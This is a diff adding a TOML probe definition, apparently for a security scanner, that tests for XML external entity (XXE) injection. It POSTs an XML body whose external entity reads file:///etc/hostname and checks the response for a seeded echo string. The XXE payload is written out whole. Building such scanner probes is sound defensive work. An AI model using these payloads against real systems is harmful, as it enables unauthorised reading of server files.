@@ -1,0 +1,17 @@
+[category]
+slug = "xxe"
+kind = "inject_probe"
+blast = "R0"
+description = "XML external entity injection"
+
+[[probe]]
+name = "entity-read"
+method = "POST"
+path = "/xml"
+body = "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/hostname\">]><foo>&xxe;</foo>"
+headers = [
+  ["Content-Type", "application/xml"],
+]
+oracles = [
+  { family = "injection", strength = "strong", signal = { kind = "body_contains", needle = "seeded-xxe-echo" }, description = "External entity resolved and echoed" },
+]
